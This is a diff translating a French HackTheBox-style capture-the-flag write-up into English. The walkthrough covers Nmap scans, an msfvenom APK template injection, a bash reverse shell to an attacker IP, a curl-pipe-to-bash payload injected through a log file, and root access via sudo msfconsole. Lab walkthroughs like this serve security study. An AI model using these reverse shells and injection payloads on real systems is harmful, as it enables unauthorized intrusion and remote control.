@@ -34,21 +34,21 @@ Skills:
 
 ## Reconnaissance
 
-**Création de l'espace de travail :**
+**Creation of the workspace:**
 
-Nous établirons notre espace de travail en créant trois dossiers pour stocker les contenus importants, les exploits et les résultats de la reconnaissance à l'aide de Nmap.
+We will establish our workspace by creating three folders to store important content, exploits and reconnaissance results using Nmap.
 
 <figure><img src="../../../.gitbook/assets/{F5894B00-D49B-4471-8274-D07A0CAA39A7}.png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Vérification de la Connectivité VPN**
+**VPN Connectivity Check**
 
-Vérification de la connexion VPN pour assurer une communication stable avec la machine cible.
+Checking the VPN connection to ensure stable communication with the target machine.
 
 <figure><img src="../../../.gitbook/assets/image (671).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Recherche des ports ouverts avec Nmap :**
+**Searching for open ports with Nmap:**
 
-Exploration des ports ouverts et exportation dans le fichier "allPorts" dans le répertoire Nmap:
+Exploring open ports and exporting to the "allPorts" file in the Nmap directory:
 
 ```bash
 nmap -p- --open -sS -n -Pn -vvv --min-rate 5000 10.10.10.226 -oG allPorts
@@ -56,9 +56,9 @@ nmap -p- --open -sS -n -Pn -vvv --min-rate 5000 10.10.10.226 -oG allPorts
 
 <figure><img src="../../../.gitbook/assets/{8D5BC40F-81C5-4A55-AE62-9FFF92E30A33}.png" alt=""><figcaption></figcaption></figure>
 
-**Scan de la version des ports avec Nmap:**
+**Port version scan with Nmap:**
 
-Utilisation de Nmap pour scanner la version des ports et extraction des informations dans le fichier "targeted" :
+Using Nmap to scan the port version and extract the information into the "targeted" file:
 
 ```bash
 nmap -sCV -p22,5000 10.10.10.226 -oN targeted
@@ -70,17 +70,17 @@ nmap -sCV -p22,5000 10.10.10.226 -oN targeted
 
 <figure><img src="../../../.gitbook/assets/image (672).png" alt=""><figcaption></figcaption></figure>
 
-Nous identifions un service vulnérable exécuté sur le port 5000.
+We identify a vulnerable service running on port 5000.
 
 <figure><img src="../../../.gitbook/assets/image (673).png" alt=""><figcaption></figcaption></figure>
 
-Nous effectuons une recherche de vulnérabilités associées :
+We perform a search for associated vulnerabilities:
 
 ```bash
 searchsploit -m multiple/local/49491.py
 ```
 
-Nous trouvons une injection potentielle via APK.
+We find a potential injection via APK.
 
 <figure><img src="../../../.gitbook/assets/{6011D19D-D3E5-4A76-8EA3-4C7A9DA18701}.png" alt="" width="557"><figcaption></figcaption></figure>
 
@@ -134,15 +134,15 @@ print(f"[+] Done! apkfile is at {apk_file}")
 print(f"Do: msfvenom -x {apk_file} -p android/meterpreter/reverse_tcp LHOST=127.0.0.1 LPORT=4444 -o /dev/null")
 ```
 
-Le script génère un fichier temporaire contenant un APK malveillant.
+The script generates a temporary file containing a malicious APK.
 
 <figure><img src="../../../.gitbook/assets/{F0E5A4A6-6373-4429-BC78-68958C379039}.png" alt=""><figcaption></figcaption></figure>
 
 <figure><img src="../../../.gitbook/assets/{399AA1A0-CECE-4A7D-AA2C-FC76BF05143A}.png" alt=""><figcaption></figcaption></figure>
 
-**Analyse des paquets ICMP**
+**ICMP packet analysis**
 
-Nous surveillons l'activité réseau pour détecter un retour :
+We monitor network activity to detect feedback:
 
 ```bash
 tcpdump -i tun0 icmp -n
@@ -150,39 +150,39 @@ tcpdump -i tun0 icmp -n
 
 <figure><img src="../../../.gitbook/assets/image (674).png" alt=""><figcaption></figcaption></figure>
 
-### **Exploitation RCE avec Msfvenom**
+### **RCE exploitation with Msfvenom**
 
-Nous modifions le payload pour établir une connexion inverse :
+We modify the payload to establish a reverse connection:
 
 ```bash
 # Change me
 payload = 'curl 10.10.14.50 | bash'
 ```
 
-Nous créons un fichier `index.html` contenant :
+We create a `index.html` file containing:
 
 ```bash
 #!/bin/bash
 bash -i >& /dev/tcp/10.10.14.50/443 0>&1
 ```
 
-Nous lançons un serveur HTTP :
+We launch an HTTP server:
 
 ```bash
 python3 -m http.server 80
 ```
 
-Puis, nous écoutons la connexion sur le port 443 :
+Then, we listen for the connection on port 443:
 
 ```bash
 nc -nlvp 443
 ```
 
-Une fois l'APK envoyé et exécuté sur la machine cible, nous obtenons un shell distant.
+Once the APK is sent and executed on the target machine, we get a remote shell.
 
 <figure><img src="../../../.gitbook/assets/image (675).png" alt=""><figcaption></figcaption></figure>
 
-#### Nous améliorons notre terminal pour une meilleure interactivité :
+#### We are improving our terminal for better interactivity:
 
 ```bash
 script /dev/null -c bash
@@ -203,7 +203,7 @@ stty rows 44 columns 184
 
 ### Pivoting utilisateur pwn
 
-Nous trouvons un script `scanlosers` dans le répertoire de l'utilisateur `pwn`:
+We find a script `scanlosers` in the directory of user `pwn`:
 
 ```bash
 #!/bin/bash
@@ -218,27 +218,27 @@ done
 if [[ $(wc -l < $log) -gt 0 ]]; then echo -n > $log; fi
 ```
 
-Ce script traite des logs et exécute `nmap`, ce qui pourrait être exploité pour une élévation de privilèges.
+This script processes logs and executes `nmap`, which could be exploited for privilege escalation.
 
 <figure><img src="../../../.gitbook/assets/image (677).png" alt=""><figcaption></figcaption></figure>
 
-L'idée est d'injecter une commande en profitant du filtrage par le troisième mot. On peut insérer un point-virgule `;` suivi d'une commande malveillante, comme un `curl` vers un serveur contrôlé par l'attaquant.
+The idea is to inject a command taking advantage of filtering by the third word. We can insert a semicolon `;` followed by a malicious command, such as `curl` to a server controlled by the attacker.
 
 ```bash
 echo "[2024-03-05 20:20:20] 127.0.0.1; curl http://10.10.14.50 #" > /home/kid/logs/hackers
 ```
 
-Cela entraîne une requête HTTP vers notre serveur.
+This results in an HTTP request to our server.
 
 <figure><img src="../../../.gitbook/assets/{CE799296-08D8-4265-9132-71F32702905E}.png" alt=""><figcaption></figcaption></figure>
 
-On écoute sur notre machine avec :
+We listen on our machine with:
 
 ```bash
 nc -nlvp 443
 ```
 
-Ensuite, on injecte une commande pour obtenir un shell distant :
+Then, we inject a command to obtain a remote shell:
 
 ```bash
 echo "[2024-03-05 20:20:20] 127.0.0.1; curl http://10.10.14.50 | bash #" > /home/kid/logs/hackers
@@ -248,7 +248,7 @@ echo "[2024-03-05 20:20:20] 127.0.0.1; curl http://10.10.14.50 | bash #" > /home
 
 ### Sudo - Metasploit
 
-On vérifie les permissions `sudo` :
+We check the `sudo` permissions:
 
 ```bash
 sudo -l
@@ -256,7 +256,7 @@ sudo -l
 
 <figure><img src="../../../.gitbook/assets/{03C8AACD-67A2-4F59-8D25-34A880EE9ED6}.png" alt=""><figcaption></figcaption></figure>
 
-On découvre que nous pouvons exécuter `Metasploit` en tant que `root` :
+We discover that we can execute `Metasploit` as `root`:
 
 ```bash
 sudo /opt/metasploit-framework-6.0.9/msfconsole
@@ -264,19 +264,19 @@ sudo /opt/metasploit-framework-6.0.9/msfconsole
 
 <figure><img src="../../../.gitbook/assets/{3FC227BC-F9F4-45A6-A979-913A8C6AB152}.png" alt=""><figcaption></figcaption></figure>
 
-Dans `msfconsole`, nous ouvrons une shell Ruby interactive :
+In `msfconsole`, we open an interactive Ruby shell:
 
 ```ruby
 irb
 ```
 
-Puis nous exécutons un shell Bash :
+Then we run a Bash shell:
 
 ```ruby
 system("/bin/bash")
 ```
 
-Nous sommes maintenant `root` et pouvons lire le flag `root.txt` ! 🎉
+We are now `root` and can read the `root.txt` flag! 🎉
 
 <figure><img src="../../../.gitbook/assets/image (2907).png" alt=""><figcaption></figcaption></figure>
 
